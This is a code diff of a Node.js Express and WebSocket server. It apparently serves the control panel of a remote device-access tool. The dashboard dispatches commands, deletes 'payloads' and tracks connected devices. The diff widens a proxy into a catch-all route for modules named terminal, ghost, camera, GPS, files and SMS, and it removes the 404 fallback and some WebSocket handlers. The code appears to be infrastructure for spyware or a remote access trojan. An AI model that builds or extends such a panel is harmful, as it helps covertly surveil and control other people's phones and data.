             <div style="text-align: center; margin-top: 20px;">
-                <button class="btn btn-refresh" onclick="window.location.reload();">REFRESH VAULT</button>
+                <button class="btn" onclick="location.reload()" style="padding: 10px 30px; font-size: 0.75rem; display: inline-block; margin: 0 auto;">REFRESH VAULT</button>
             </div>
         </div>
 
@@ -947,7 +945,7 @@ app.get('/', (req, res) => {
             .then(data => {
                 if (data.success) {
                     showToast("DEVICE_RENAMED");
-                    setTimeout(() => window.location.reload(), 800);
+                    setTimeout(() => location.reload(), 800);
                 } else {
                     showToast('Failed to update name: ' + (data.error || 'Unknown error'), "error");
                 }
@@ -987,7 +985,7 @@ app.get('/', (req, res) => {
             .then(r => {
                 if (r.ok) {
                     showToast('[DISPATCH_SUCCESS] Command "' + label + '" executed.');
-                    setTimeout(() => window.location.reload(), 2000);
+                    setTimeout(() => location.reload(), 2000);
                 } else {
                     showToast('Dispatch failed (Status ' + r.status + ')', 'error');
                 }
@@ -1006,7 +1004,7 @@ app.get('/', (req, res) => {
             .then(data => {
                 if (data.success) {
                     showToast("PAYLOAD_DELETED");
-                    setTimeout(() => window.location.reload(), 800);
+                    setTimeout(() => location.reload(), 800);
                 } else {
                     showToast('Failed to delete file: ' + (data.error || 'Unknown error'), "error");
                 }
@@ -1022,8 +1020,8 @@ app.get('/', (req, res) => {
     res.send(html);
 });
 
-// Device Tunnel Proxy Routes (Proxies directly to device; device handles its own passcode auth via AuthController/PasswordHasher)
-app.all('/proxy*', (req, res) => {
+// Catch-All Device Proxy Handler (Proxies all module tabs: /terminal, /ghost, /camera, /gps, /files, /sms, etc.)
+app.all('*', (req, res) => {
     if (req.path === '/favicon.ico') return res.status(404).end();
 
     let deviceId = req.query.deviceId;
@@ -1045,7 +1043,7 @@ app.all('/proxy*', (req, res) => {
             }
         }
         deviceId = latestDevice || Array.from(devices.keys())[0];
-    }
+	}
 
     if (deviceId) {
         lastActiveDeviceId = deviceId;
@@ -1096,25 +1094,11 @@ app.all('/proxy*', (req, res) => {
     }, 25000);
 });
 
-// Fallback route for all unhandled requests
-app.all('*', (req, res) => {
-    return res.status(404).send('<!DOCTYPE html><html><body style="background:#02080d;color:#00f2ff;font-family:sans-serif;padding:40px;text-align:center;"><h2>404 NOT FOUND</h2><p>The requested endpoint does not exist.</p></body></html>');
-});
-
 const http = require('http');
 const WebSocket = require('ws');
 
 const server = http.createServer(app);
 const wss = new WebSocket.Server({ server, path: '/ws' });
-
-function broadcastWebSocketEvent(eventType, payload) {
-    const msg = JSON.stringify({ type: eventType, data: payload, timestamp: new Date().toISOString() });
-    wss.clients.forEach(client => {
-        if (client.readyState === WebSocket.OPEN) {
-            try { client.send(msg); } catch (e) {}
-        }
-    });
-}
 
 // 25s Ping/Pong Keep-Alive Interval to prevent Render / Railway / Fly.io proxy timeouts
 const wsKeepAliveInterval = setInterval(() => {
@@ -1128,14 +1112,6 @@ const wsKeepAliveInterval = setInterval(() => {
 wss.on('connection', (ws) => {
     ws.isAlive = true;
     ws.on('pong', () => { ws.isAlive = true; });
-    ws.on('message', (message) => {
-        try {
-            const parsed = JSON.parse(message.toString());
-            if (parsed.type === 'PING') {
-                ws.send(JSON.stringify({ type: 'PONG' }));
-            }
-        } catch (e) {}
-    });
 });
 
 wss.on('close', () => {
